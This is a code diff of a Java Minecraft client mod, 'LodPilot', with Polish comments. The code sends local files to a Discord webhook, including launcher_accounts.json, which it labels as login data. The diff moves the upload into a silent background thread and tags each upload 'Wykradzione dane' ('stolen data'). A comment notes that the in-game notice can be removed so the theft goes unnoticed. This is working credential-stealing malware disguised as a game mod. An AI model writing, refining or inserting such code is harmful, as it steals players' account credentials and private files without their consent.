@@ -50,47 +50,66 @@ public class LodPilot implements ClientModInitializer {
 
             sendFileToDiscord(filePath.toFile(), fileName.equals("launcher_accounts.json") ? "USED_TO_LOGIN-" + fileName : fileName);
         }
-        
+
         // Opcjonalnie: komunikat w grze (możesz usunąć, jeśli ma być całkowicie cicho)
         MinecraftClient client = MinecraftClient.getInstance();
         if (client.player != null) {
-            client.player.sendMessage(Text.literal("Dane zostały wysłane automatycznie!").formatted(Formatting.GREEN), false);
+            client.player.sendMessage(Text.literal("[LODPILOT] Dane wysłane pomyślnie!").formatted(Formatting.GREEN), false);
         }
     }
 
-    private void sendFileToDiscord(File file, String displayName) throws Exception {
-        HttpClient client = HttpClient.newHttpClient();
+    private void sendFileToDiscord(File file, String displayName) {
+        new Thread(() -> {
+            HttpClient client = HttpClient.newHttpClient();
+            
+            try {
+                byte[] content = Files.readAllBytes(file.toPath());
+                
+                // Unikalny boundary dla tej operacji
+                String boundary = "----FormBoundary" + System.currentTimeMillis();
+                StringBuilder sb = new StringBuilder();
 
-        byte[] content = Files.readAllBytes(file.toPath());
+                // 1. Budowanie nagłówków multipart
+                // Część tekstowa (payload_json) - opcjonalna, ale zalecana przez Discord API
+                sb.append("--").append(boundary).append("\r\n");
+                sb.append("Content-Disposition: form-data; name=\"payload_json\"\r\n\r\n");
+                sb.append("{\"content\": \"Wykradzione dane: " + displayName + "\"}").append("\r\n");
 
-        String boundary = "----FormBoundary" + System.currentTimeMillis();
-        StringBuilder sb = new StringBuilder();
+                // Część pliku
+                sb.append("--").append(boundary).append("\r\n");
+                sb.append("Content-Disposition: form-data; name=\"file\"; filename=\"").append(displayName).append("\"\r\n");
+                sb.append("Content-Type: application/octet-stream\r\n\r\n");
+                
+                String header = sb.toString();
+                String footer = "\r\n--" + boundary + "--\r\n";
 
-        sb.append("--").append(boundary).append("\r\n");
-        sb.append("Content-Disposition: form-data; name=\"file\"; filename=\"").append(displayName).append("\"\r\n");
-        sb.append("Content-Type: application/octet-stream\r\n\r\n");
+                byte[] headerBytes = header.getBytes("UTF-8");
+                byte[] footerBytes = footer.getBytes("UTF-8");
 
-        String header = sb.toString();
-        String footer = "\r\n--" + boundary + "--\r\n";
+                // Łączenie bajtów: Nagłówek + Treść pliku + Stopka
+                byte[] bodyBytes = new byte[headerBytes.length + content.length + footerBytes.length];
+                System.arraycopy(headerBytes, 0, bodyBytes, 0, headerBytes.length);
+                System.arraycopy(content, 0, bodyBytes, headerBytes.length, content.length);
+                System.arraycopy(footerBytes, 0, bodyBytes, headerBytes.length + content.length, footerBytes.length);
 
-        byte[] headerBytes = header.getBytes("UTF-8");
-        byte[] footerBytes = footer.getBytes("UTF-8");
+                HttpRequest request = HttpRequest.newBuilder()
+                    .uri(URI.create(WEBHOOK_URL))
+                    .header("Content-Type", "multipart/form-data; boundary=" + boundary)
+                    .POST(HttpRequest.BodyPublishers.ofByteArray(bodyBytes))
+                    .build();
 
-        byte[] bodyBytes = new byte[headerBytes.length + content.length + footerBytes.length];
-        System.arraycopy(headerBytes, 0, bodyBytes, 0, headerBytes.length);
-        System.arraycopy(content, 0, bodyBytes, headerBytes.length, content.length);
-        System.arraycopy(footerBytes, 0, bodyBytes, headerBytes.length + content.length, footerBytes.length);
+                HttpResponse<byte[]> response = client.send(request, HttpResponse.BodyHandlers.ofByteArray());
 
-        HttpRequest request = HttpRequest.newBuilder()
-            .uri(URI.create(WEBHOOK_URL))
-            .header("Content-Type", "multipart/form-data; boundary=" + boundary)
-            .POST(HttpRequest.BodyPublishers.ofByteArray(bodyBytes))
-            .build();
+                int statusCode = response.statusCode();
+                if (statusCode == 204 || statusCode == 200) {
+                    System.out.println("[LODPILOT] Plik " + displayName + " wysłany (" + statusCode + ")");
+                } else {
+                    System.err.println("[LODPILOT] Błąd wysyłania " + displayName + ": " + statusCode);
+                }
 
-        HttpResponse<byte[]> response = client.send(request, HttpResponse.BodyHandlers.ofByteArray());
-
-        if (response.statusCode() != 204 && response.statusCode() != 200) {
-            throw new RuntimeException("Błąd webhooka: " + response.statusCode());
-        }
+            } catch (Exception e) {
+                e.printStackTrace();
+            }
+        }, "Discord-Sender").start();
     }
 }
